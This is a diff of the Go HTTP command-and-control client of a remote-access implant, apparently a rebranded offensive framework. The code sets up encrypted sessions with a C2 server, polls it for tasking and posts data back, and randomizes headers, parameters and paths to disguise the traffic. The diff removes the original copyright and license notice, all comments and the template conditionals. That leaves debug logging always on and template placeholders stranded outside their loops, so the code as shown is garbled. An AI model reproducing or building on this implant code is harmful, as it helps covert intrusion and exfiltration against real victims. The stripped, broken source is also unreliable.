@@ -1,24 +1,6 @@
 package httpclient
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
 
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
-
-// {{if .Config.IncludeHTTP}}
 
 import (
 	"bytes"
@@ -34,10 +16,8 @@ import (
 	"sync"
 	"time"
 
-	// {{if .Config.Debug}}
 	"log"
 
-	// {{end}}
 
 	"github.com/cryptdefender3232/phantom/implant/phantom/cryptography"
 	"github.com/cryptdefender3232/phantom/implant/phantom/encoders"
@@ -50,23 +30,20 @@ var (
 	goHTTPDriver = "go"
 
 	userAgent          = "{{GenerateUserAgent}}"
-	NonceQueryArgChars = "{{.HTTPC2ImplantConfig.NonceQueryArgChars}}" // "abcdefghijklmnopqrstuvwxyz"
-	NonceQueryLength   = "{{.HTTPC2ImplantConfig.NonceQueryLength}}"   // 8
-	NonceMode          = "{{.HTTPC2ImplantConfig.NonceMode}}"          // Url or UrlParam
+	NonceQueryArgChars = "{{.HTTPC2ImplantConfig.NonceQueryArgChars}}"
+	NonceQueryLength   = "{{.HTTPC2ImplantConfig.NonceQueryLength}}"
+	NonceMode          = "{{.HTTPC2ImplantConfig.NonceMode}}"
 
 	ErrClosed                             = errors.New("http session closed")
 	ErrStatusCodeUnexpected               = errors.New("unexpected http response code")
 	TimeDelta               time.Duration = 0
 )
 
-// {{if .Config.Debug}} -- UNIT TESTS ONLY
 func SetNonceQueryArgChars(queryArgs string) {
 	NonceQueryArgChars = queryArgs
 }
 
-// {{end}}
 
-// HTTPOptions - c2 specific configuration options
 type HTTPOptions struct {
 	Driver               string
 	NetTimeout           time.Duration
@@ -84,7 +61,6 @@ type HTTPOptions struct {
 	AskProxyCreds bool
 }
 
-// ParseHTTPOptions - Parse c2 specific configuration options
 func ParseHTTPOptions(c2URI *url.URL) *HTTPOptions {
 	netTimeout, err := time.ParseDuration(c2URI.Query().Get("net-timeout"))
 	if err != nil {
@@ -125,7 +101,6 @@ func ParseHTTPOptions(c2URI *url.URL) *HTTPOptions {
 	}
 }
 
-// HTTPStartSession - Attempts to start a session with a given address
 func HTTPStartSession(address string, pathPrefix string, opts *HTTPOptions) (*PhantomHTTPClient, error) {
 	var client *PhantomHTTPClient
 	var err error
@@ -139,12 +114,11 @@ func HTTPStartSession(address string, pathPrefix string, opts *HTTPOptions) (*Ph
 		}
 	}
 	if (err != nil && !opts.NoFallback) || opts.ForceHTTP {
-		// If we're using default ports then switch to 80
 		if strings.HasSuffix(address, ":443") {
 			address = fmt.Sprintf("%s:80", address[:len(address)-4])
 		}
 
-		client = httpClient(address, opts) // Fallback to insecure HTTP
+		client = httpClient(address, opts)
 		client.Options = opts
 		client.PathPrefix = pathPrefix
 		err = client.SessionInit()
@@ -155,12 +129,10 @@ func HTTPStartSession(address string, pathPrefix string, opts *HTTPOptions) (*Ph
 	return client, nil
 }
 
-// HTTPDriver - The interface to send/recv HTTP data
 type HTTPDriver interface {
 	Do(*http.Request) (*http.Response, error)
 }
 
-// PhantomHTTPClient - Helper struct to keep everything together
 type PhantomHTTPClient struct {
 	Origin     string
 	PathPrefix string
@@ -168,7 +140,6 @@ type PhantomHTTPClient struct {
 	ProxyURL   string
 	SessionCtx *cryptography.CipherContext
 	SessionID  string
-	// pollTimeout time.Duration
 	pollCancel context.CancelFunc
 	pollMutex  *sync.Mutex
 	Closed     bool
@@ -176,7 +147,6 @@ type PhantomHTTPClient struct {
 	Options *HTTPOptions
 }
 
-// SessionInit - Initialize the session
 func (s *PhantomHTTPClient) SessionInit() error {
 	sKey := cryptography.RandomSymmetricKey()
 	s.SessionCtx = cryptography.NewCipherContext(sKey)
@@ -185,9 +155,7 @@ func (s *PhantomHTTPClient) SessionInit() error {
 
 	encryptedSessionInit, err := cryptography.AgeKeyExToServer(data)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("Nacl encrypt failed %v", err)
-		// {{end}}
 		return err
 	}
 	err = s.establishSessionID(encryptedSessionInit)
@@ -197,7 +165,6 @@ func (s *PhantomHTTPClient) SessionInit() error {
 	return nil
 }
 
-// NonceQueryArgument - Adds a nonce query argument to the URL
 func (s *PhantomHTTPClient) NonceQueryArgument(uri *url.URL, value uint64) *url.URL {
 	argValue := fmt.Sprintf("%d", value)
 	for i := 0; i < util.Intn(3); i++ {
@@ -230,7 +197,6 @@ func (s *PhantomHTTPClient) NonceQueryArgument(uri *url.URL, value uint64) *url.
 	}
 }
 
-// OTPQueryArgument - Adds an OTP query argument to the URL
 func (s *PhantomHTTPClient) OTPQueryArgument(uri *url.URL, value string) *url.URL {
 	values := uri.Query()
 	key1 := NonceQueryArgChars[util.Intn(len(NonceQueryArgChars))]
@@ -262,16 +228,13 @@ func (s *PhantomHTTPClient) newHTTPRequest(method string, uri *url.URL, body io.
 		Method      string
 	}
 
-	// HTTP C2 Profile headers
 	extraHeaders := []nameValueProbability{
-		// {{range $header := .HTTPC2ImplantConfig.Headers}}
 		{
 			Name:        "{{$header.Name}}",
 			Value:       "{{$header.Value}}",
 			Probability: "{{$header.Probability}}",
 			Method:      "{{$header.Method}}",
 		},
-		// {{end}}
 	}
 
 	for _, header := range extraHeaders {
@@ -279,9 +242,7 @@ func (s *PhantomHTTPClient) newHTTPRequest(method string, uri *url.URL, body io.
 		if len(header.Method) > 0 && header.Method != method {
 			continue
 		}
-		// {{if .Config.Debug}}
 		log.Printf("Rolling to add HTTP header '%s: %s' (%s)", header.Name, header.Value, header.Probability)
-		// {{end}}
 		probability, _ := strconv.Atoi(header.Probability)
 		if 0 < probability {
 			roll := util.Intn(99) + 1
@@ -293,14 +254,12 @@ func (s *PhantomHTTPClient) newHTTPRequest(method string, uri *url.URL, body io.
 	}
 
 	extraURLParams := []nameValueProbability{
-		// {{range $param := .HTTPC2ImplantConfig.ExtraURLParameters}}
 		{
 			Name:        "{{$param.Name}}",
 			Value:       "{{$param.Value}}",
 			Probability: "{{$param.Probability}}",
 			Method:      "{{$param.Method}}",
 		},
-		// {{end}}
 	}
 	queryParams := req.URL.Query()
 	for _, param := range extraURLParams {
@@ -320,17 +279,13 @@ func (s *PhantomHTTPClient) newHTTPRequest(method string, uri *url.URL, body io.
 	return req
 }
 
-// Do - Wraps http.Client.Do with a context
 func (s *PhantomHTTPClient) DoPoll(req *http.Request) (*http.Response, []byte, error) {
-	// NOTE: We must atomically manage the context
 	s.pollMutex.Lock()
 	ctx, cancel := context.WithCancel(req.Context())
 	s.pollCancel = cancel
 	defer func() {
 		if s.pollCancel != nil {
-			// {{if .Config.Debug}}
 			log.Printf("Cancelling poll context")
-			// {{end}}
 			s.pollCancel()
 		}
 		s.pollCancel = nil
@@ -347,28 +302,22 @@ func (s *PhantomHTTPClient) DoPoll(req *http.Request) (*http.Response, []byte, e
 		case <-ctx.Done():
 			done <- ctx.Err()
 		case <-time.After(s.Options.PollTimeout):
-			// {{if .Config.Debug}}
 			log.Printf("[http] poll timeout error!")
-			// {{end}}
 			done <- http.ErrHandlerTimeout
 		default:
 			if err == nil && resp != nil {
 				data, err = io.ReadAll(resp.Body)
 				defer resp.Body.Close()
 			}
-			// {{if .Config.Debug}}
 			if err != nil {
 				log.Printf("[http] poll failed to read all response: %s", err)
 			}
-			// {{end}}
 			done <- err
 		}
 	}()
 	return resp, data, <-done
 }
 
-// We do our own POST here because the server doesn't have the
-// session key yet.
 func (s *PhantomHTTPClient) establishSessionID(sessionInit []byte) error {
 	nonce, encoder := encoders.RandomEncoder(0)
 	payload, _ := encoder.Encode(sessionInit)
@@ -378,62 +327,46 @@ func (s *PhantomHTTPClient) establishSessionID(sessionInit []byte) error {
 	s.NonceQueryArgument(uri, nonce)
 
 	req := s.newHTTPRequest(http.MethodPost, uri, reqBody)
-	// {{if .Config.Debug}}
 	log.Printf("[http] POST -> %s (%d bytes)", uri, len(sessionInit))
-	// {{end}}
 
 	resp, err := s.driver.Do(req)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] http response error: %s", err)
-		// {{end}}
 		return err
 	}
 	if resp.StatusCode != http.StatusOK {
 		serverDateHeader := resp.Header.Get("Date")
 		if serverDateHeader != "" {
-			// If the request failed and there is a Date header, find the time difference and save it for the next request
 			curTime := time.Now().UTC()
 			serverTime, err := time.Parse(time.RFC1123, serverDateHeader)
 			if err == nil {
 				TimeDelta = serverTime.UTC().Sub(curTime)
 			}
 		}
-		// {{if .Config.Debug}}
 		log.Printf("[http] non-200 response (%d): %v", resp.StatusCode, resp)
-		// {{end}}
 		return errors.New("send failed")
 	}
 	respData, err := io.ReadAll(resp.Body)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] response read error: %s", err)
-		// {{end}}
 		return err
 	}
 	defer resp.Body.Close()
 	data, err := encoder.Decode(respData)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] response decoder failure: %s", err)
-		// {{end}}
 		return err
 	}
 	sessionID, err := s.SessionCtx.Decrypt(data)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] response decrypt failure: %s", err)
-		// {{end}}
 		return err
 	}
 	s.SessionID = string(sessionID)
-	// {{if .Config.Debug}}
 	log.Printf("[http] New session id: %v", s.SessionID)
-	// {{end}}
 	return nil
 }
 
-// ReadEnvelope - Perform an HTTP GET request
 func (s *PhantomHTTPClient) ReadEnvelope() (*pb.Envelope, error) {
 	if s.Closed {
 		return nil, ErrClosed
@@ -445,20 +378,14 @@ func (s *PhantomHTTPClient) ReadEnvelope() (*pb.Envelope, error) {
 	nonce, encoder := encoders.RandomEncoder(0)
 	s.NonceQueryArgument(uri, nonce)
 	req := s.newHTTPRequest(http.MethodGet, uri, nil)
-	// {{if .Config.Debug}}
 	log.Printf("[http] GET -> %s", req.URL)
-	// {{end}}
 	resp, rawRespData, err := s.DoPoll(req)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] GET failed %v", err)
-		// {{end}}
 		return nil, err
 	}
 	if resp.StatusCode == http.StatusForbidden {
-		// {{if .Config.Debug}}
 		log.Printf("Server responded with invalid session for %v", s.SessionID)
-		// {{end}}
 		return nil, errors.New("invalid session")
 	}
 	if resp.StatusCode == http.StatusNoContent {
@@ -469,9 +396,7 @@ func (s *PhantomHTTPClient) ReadEnvelope() (*pb.Envelope, error) {
 		if 0 < len(rawRespData) {
 			body, err = encoder.Decode(rawRespData)
 			if err != nil {
-				// {{if .Config.Debug}}
 				log.Printf("[http] Decoding failed %s", err)
-				// {{end}}
 				return nil, err
 			}
 		}
@@ -487,22 +412,17 @@ func (s *PhantomHTTPClient) ReadEnvelope() (*pb.Envelope, error) {
 		return envelope, nil
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("[http] Unexpected status code %v", resp)
-	// {{end}}
 	return nil, ErrStatusCodeUnexpected
 }
 
-// WriteEnvelope - Perform an HTTP POST request
 func (s *PhantomHTTPClient) WriteEnvelope(envelope *pb.Envelope) error {
 	if s.Closed {
 		return ErrClosed
 	}
 	data, err := proto.Marshal(envelope)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] failed to encode request: %s", err)
-		// {{end}}
 		return err
 	}
 	if s.SessionID == "" {
@@ -510,9 +430,7 @@ func (s *PhantomHTTPClient) WriteEnvelope(envelope *pb.Envelope) error {
 	}
 	reqData, err := s.SessionCtx.Encrypt(data)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] failed to encrypt request: %s", err)
-		// {{end}}
 		return err
 	}
 
@@ -522,25 +440,17 @@ func (s *PhantomHTTPClient) WriteEnvelope(envelope *pb.Envelope) error {
 	encodedValue, _ := encoder.Encode(reqData)
 	reader := bytes.NewReader(encodedValue)
 
-	// {{if .Config.Debug}}
 	log.Printf("[http] POST -> %s (%d bytes)", uri, len(reqData))
-	// {{end}}
 
 	req := s.newHTTPRequest(http.MethodPost, uri, reader)
 	resp, err := s.driver.Do(req)
-	// {{if .Config.Debug}}
 	log.Printf("[http] POST request completed")
-	// {{end}}
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] request failed %v", err)
-		// {{end}}
 		return err
 	}
 	if resp.StatusCode != http.StatusAccepted {
-		// {{if .Config.Debug}}
 		log.Printf("[http] non-202 response (%d): %v", resp.StatusCode, resp)
-		// {{end}}
 		return ErrStatusCodeUnexpected
 	}
 	return nil
@@ -555,7 +465,6 @@ func (s *PhantomHTTPClient) CloseSession() error {
 	}
 	s.Closed = true
 
-	// Cancel any pending poll request
 	s.pollMutex.Lock()
 	defer s.pollMutex.Unlock()
 	if s.pollCancel != nil {
@@ -563,30 +472,21 @@ func (s *PhantomHTTPClient) CloseSession() error {
 	}
 	s.pollCancel = nil
 
-	// Tell server session is closed
 	uri := s.parseSegments()
 	nonce, _ := encoders.RandomEncoder(0)
 	s.NonceQueryArgument(uri, nonce)
 	req := s.newHTTPRequest(http.MethodGet, uri, nil)
-	// {{if .Config.Debug}}
 	log.Printf("[http] GET -> %s", uri)
-	// {{end}}
 	resp, err := s.driver.Do(req)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] GET failed %v", err)
-		// {{end}}
 		return err
 	}
 	if resp.StatusCode != http.StatusAccepted {
-		// {{if .Config.Debug}}
 		log.Printf("[http] non-202 response (%d): %v", resp.StatusCode, resp)
-		// {{end}}
 		return errors.New("{{if .Config.Debug}}HTTP close failed (non-200 resp){{end}}")
 	}
-	// {{if .Config.Debug}}
 	log.Printf("[http] session closed")
-	// {{end}}
 	return nil
 }
 
@@ -608,18 +508,10 @@ func (s *PhantomHTTPClient) parseSegments() *url.URL {
 		extensions []string
 	)
 
-	// {{range .HTTPC2ImplantConfig.PathSegments}}
-	// {{if .IsFile}}
 	files = append(files, "{{.Value}}")
-	// {{end}}
-	// {{if not .IsFile }}
 	paths = append(paths, "{{.Value}}")
-	// {{end}}
-	// {{end}}
 
-	// {{range $extension := .HTTPC2ImplantConfig.Extensions}}
 	extensions = append(extensions, "{{$extension}}")
-	// {{end}}
 
 	curl.Path = s.pathJoinURL(s.randomPath(paths, files, extensions))
 
@@ -631,13 +523,12 @@ func (s *PhantomHTTPClient) startSessionURL() *url.URL {
 	return curl
 }
 
-// Must return at least a file name, path segments are optional
 func (s *PhantomHTTPClient) randomPath(segments []string, filenames []string, exts []string) []string {
 	genSegments := []string{}
 	if 0 < len(segments) {
 		min, _ := strconv.Atoi("{{.HTTPC2ImplantConfig.MinPathLength}}")
 		max, _ := strconv.Atoi("{{.HTTPC2ImplantConfig.MaxPathLength}}")
-		n := util.Intn(max-min+1) + min // How many segments?
+		n := util.Intn(max-min+1) + min
 		for range n {
 			seg := segments[util.Intn(len(segments))]
 			genSegments = append(genSegments, seg)
@@ -646,24 +537,19 @@ func (s *PhantomHTTPClient) randomPath(segments []string, filenames []string, ex
 	filename := filenames[util.Intn(len(filenames))]
 	ext := exts[util.Intn(len(exts))]
 
-	// {{if .Config.Debug}}
 	log.Printf("[http] segments = %v, filename = %s, ext = %s", genSegments, filename, ext)
-	// {{end}}
 	if ext != "" {
 		genSegments = append(genSegments, fmt.Sprintf("%s.%s", filename, ext))
 	}
 	return genSegments
 }
 
-// [ HTTP(S) Clients ] ------------------------------------------------------------
 
 func httpClient(address string, opts *HTTPOptions) *PhantomHTTPClient {
 	origin := fmt.Sprintf("http://%s", address)
 	driver, err := GetHTTPDriver(origin, false, opts)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] failed to initialize driver: %v", err)
-		// {{end}}
 		return nil
 	}
 	client := &PhantomHTTPClient{
@@ -680,9 +566,7 @@ func httpsClient(address string, opts *HTTPOptions) *PhantomHTTPClient {
 	origin := fmt.Sprintf("https://%s", address)
 	driver, err := GetHTTPDriver(origin, true, opts)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("[http] failed to initialize driver: %v", err)
-		// {{end}}
 		return nil
 	}
 	client := &PhantomHTTPClient{
@@ -695,4 +579,3 @@ func httpsClient(address string, opts *HTTPOptions) *PhantomHTTPClient {
 	return client
 }
 
-// {{end}} -IncludeHTTP
